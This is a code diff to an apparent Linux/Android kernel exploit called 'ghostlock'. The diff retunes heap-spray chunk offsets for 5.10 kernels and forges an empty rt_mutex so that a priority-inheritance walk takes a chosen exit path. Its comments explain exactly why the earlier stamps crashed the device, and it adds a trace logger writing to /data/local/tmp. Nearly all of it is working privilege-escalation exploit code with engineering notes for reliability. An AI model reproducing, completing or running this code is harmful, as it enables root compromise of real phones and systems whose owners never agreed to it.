@@ -1,4 +1,5 @@
 #include "common.h"
+#include <cstdarg>
 #include "kernel/runtime_struct_offsets.h"
 
 #include <array>
@@ -338,7 +339,13 @@ namespace ghostlock::support {
             session::g_exploit_session.profile,
             [](auto policy) { return std::decay_t<decltype(policy)>::tcp_payload_layout; });
         long long payload_delta = tcp_layout ? 0 : kernel::SKB_DATA_DELTA;
-        size_t chunk_bias = tcp_layout ? 0xe80 : static_cast<size_t>(kernel::SKB_FRAG_BIAS);
+        /* 5.10 socketpair skbs copy the stream at page-offset 0, so the
+         * fake-lock zeros must sit at page-offset LOCK_OFF: bias 0 puts the
+         * LOCK_OFF stamp at chunk+0xe80 = fake_lock. The 6.1-tuned 0xe80 bias
+         * shifted every stamp by 0x1d00, leaving fake_lock pointing at an
+         * unstamped (nonzero) mm-template field - the walk's trylock then
+         * spins forever on garbage and the watchdog reboots. */
+        size_t chunk_bias = tcp_layout ? 0 : static_cast<size_t>(kernel::SKB_FRAG_BIAS);
         size_t fake_task_off = tcp_layout ? kernel::TCP_FAKE_TASK_OFF : static_cast<size_t>(kernel::FAKE_TASK_OFF);
 
         uintptr_t payload_base = base + static_cast<uintptr_t>(payload_delta);
@@ -374,10 +381,17 @@ namespace ghostlock::support {
         for (size_t chunk = 0; chunk < kernel::SKB_SEND_SIZE; chunk += kernel::ORDER3_SIZE) {
             unsigned char *p = skb_buf() + chunk + chunk_bias;
 
+            /* The fake lock the PI walk dequeues through must be an EMPTY
+             * rt_mutex: wait_lock=0 (trylock ok), waiters.rb_root=NULL and
+             * leftmost=NULL (trivial enqueue, no comparator derefs), owner=NULL
+             * (the walk takes the owner-NULL exit at 696-705 right after the
+             * erase, instead of hopping onto the fake task whose unstamped
+             * thread_info kills task_rq_lock). The exit-path wake targets the
+             * poisoned node's task field = init_task = no-op. */
             put32(p, kernel::LOCK_OFF + 0x00, 0);
-            put64(p, kernel::LOCK_OFF + 0x08, (session::g_exploit_session.heap.current.fake_w0));
-            put64(p, kernel::LOCK_OFF + 0x10, (session::g_exploit_session.heap.current.fake_w0));
-            put64(p, kernel::LOCK_OFF + 0x18, (session::g_exploit_session.heap.current.fake_task) | 1);
+            put64(p, kernel::LOCK_OFF + 0x08, 0);
+            put64(p, kernel::LOCK_OFF + 0x10, 0);
+            put64(p, kernel::LOCK_OFF + 0x18, 0);
 
             if (compact) {
                 /* Words ride the erase relink: pc = value, rb_left = dest,
@@ -752,5 +766,27 @@ namespace ghostlock::support {
                        max_attempts, ms_since(&t_good));
         }
         return 0;
+    }
+} // namespace ghostlock::support
+
+namespace ghostlock::support {
+    void gl_log(const char *fmt, ...) {
+        static int trace_fd = -2;
+        va_list ap;
+        va_start(ap, fmt);
+        vprintf(fmt, ap);
+        va_end(ap);
+        if (trace_fd == -2) {
+            const int raw = open("/data/local/tmp/gl_trace.log",
+                                 O_WRONLY | O_CREAT | O_APPEND | O_CLOEXEC, 0666);
+            trace_fd = raw < 0 ? -1 : fcntl(raw, F_DUPFD_CLOEXEC, 700);
+            if (raw >= 0 && trace_fd >= 0) close(raw);
+        }
+        if (trace_fd >= 0) {
+            va_start(ap, fmt);
+            vdprintf(trace_fd, fmt, ap);
+            va_end(ap);
+            fsync(trace_fd);
+        }
     }
 } // namespace ghostlock::support
